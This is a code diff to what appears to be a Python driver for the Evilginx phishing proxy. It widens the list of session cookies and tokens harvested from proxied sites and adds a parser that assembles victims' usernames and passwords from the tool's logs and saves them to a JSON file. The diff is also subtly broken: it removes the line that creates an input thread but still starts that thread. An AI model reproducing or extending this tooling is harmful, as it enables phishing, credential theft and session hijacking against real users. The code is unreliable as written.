@@ -56,7 +56,7 @@ sub_filters:
   - {triggers_on: "{domain}", orig_sub: "{subdomain}", domain: "{domain}", search: "{subdomain}.{domain}", replace: "{phish_domain}", mimes: ["text/html", "application/json", "application/javascript"]}
 auth_tokens:
   - domain: "{domain}"
-    keys: ["session_id", "auth_token", "SID", "JSESSIONID", ".*"]
+    keys: ["session_id", "auth_token", "SID", "JSESSIONID", "LBSESSION", "SMS_SESSION", "OAuth_Token", "X-Auth-Token", ".*"]
 credentials:
   username:
     key: "(?i)username|user|email|login|id|userid|user_id|account|member_id|j_username|txtUser|usr|uid"
@@ -442,6 +442,9 @@ server {{
     listen 80;
     server_name {self.domain} *.{self.domain};
     large_client_header_buffers 4 32k;
+    proxy_read_timeout 300;
+    proxy_connect_timeout 300;
+    proxy_send_timeout 300; 
 
     location / {{
         {'return 301 https://$host$request_uri;' if ssl_cert else 'proxy_pass http://127.0.0.1:8080;'}
@@ -461,6 +464,9 @@ server {{
     listen 443 ssl;
     server_name {self.domain} *.{self.domain};
     large_client_header_buffers 4 32k;
+    proxy_read_timeout 300;
+    proxy_connect_timeout 300;
+    proxy_send_timeout 300;
 
     ssl_certificate {ssl_cert};
     ssl_certificate_key {ssl_key};
@@ -598,8 +604,6 @@ class EvilginxDriver:
         t = threading.Thread(target=self._stream_output, daemon=True)
         t.start()
         
-        # Start Input Consumer Thread
-        t_in = threading.Thread(target=self._input_loop, daemon=True)
         t_in.start()
 
     def _input_loop(self):
@@ -625,12 +629,17 @@ class EvilginxDriver:
             # LOG EVERYTHING to help debug EMPTY_RESPONSE
             print(f"[EVILGINX-RAW] {clean_line}", flush=True)
             
-            # 2. Parse Credentials
-            # Example log: [15:44:21] [inf] [training] - user: victim@gmail.com | pass: password123
-            # Example log: [15:44:21] [inf] [training] - intercepted session token: ...
+            # 2. Parse Credentials (Multi-line Support)
+            # Log format: [+++] [0] Username: ...
+            # Log format: [+++] [0] Password: ...
             
+            # Legacy Single-Line Match
             if "user:" in clean_line and "pass:" in clean_line:
                 self._save_credential(clean_line)
+            
+            # Multi-line Match
+            elif "[+++]" in clean_line and ("Username:" in clean_line or "Password:" in clean_line):
+                self._save_partial_credential(clean_line)
             
             elif "intercepted session token" in clean_line:
                  self._save_session(clean_line)
@@ -641,6 +650,53 @@ class EvilginxDriver:
                 if "/" in clean_line[8:]: # Must have a path
                     self.last_lure_url = clean_line
                     print(f"[*] 🚩 Detected Lure Path: {clean_line}", flush=True)
+
+    def _save_partial_credential(self, log_line):
+        """
+        Handles split credential lines like:
+        [+++] [0] Username: foo
+        [+++] [0] Password: bar
+        """
+        if not hasattr(self, "partial_creds"):
+             self.partial_creds = {} # {session_id: {user: None, pass: None, ts: ...}}
+
+        try:
+            # Extract Session ID: [0]
+            sess_match = re.search(r"\[(\d+)\]", log_line)
+            if not sess_match: return
+            sess_id = sess_match.group(1)
+            
+            if sess_id not in self.partial_creds:
+                self.partial_creds[sess_id] = {"username": None, "password": None, "timestamp": datetime.now().isoformat()}
+
+            # Extract Username
+            if "Username:" in log_line:
+                u = log_line.split("Username:")[1].strip()
+                self.partial_creds[sess_id]["username"] = u
+            
+            # Extract Password
+            if "Password:" in log_line:
+                p = log_line.split("Password:")[1].strip()
+                self.partial_creds[sess_id]["password"] = p
+            
+            # Check if complete
+            creds = self.partial_creds[sess_id]
+            if creds["username"] and creds["password"]:
+                 print(f"[+] 💰 FULL CREDENTIAL CAPTURED (ID {sess_id}): {creds['username']}:{creds['password']}", flush=True)
+                 
+                 entry = {
+                    "timestamp": creds["timestamp"],
+                    "type": "credential",
+                    "username": creds["username"],
+                    "password": creds["password"],
+                    "source": "multi-line-capture" 
+                 }
+                 self._append_json(entry)
+                 # Clear entry to avoid dupes (or keep if updates needed? Better clear)
+                 del self.partial_creds[sess_id]
+
+        except Exception as e:
+            print(f"[-] Partial Cred Parse Error: {e}", flush=True)
 
     def _save_credential(self, log_line):
         import json
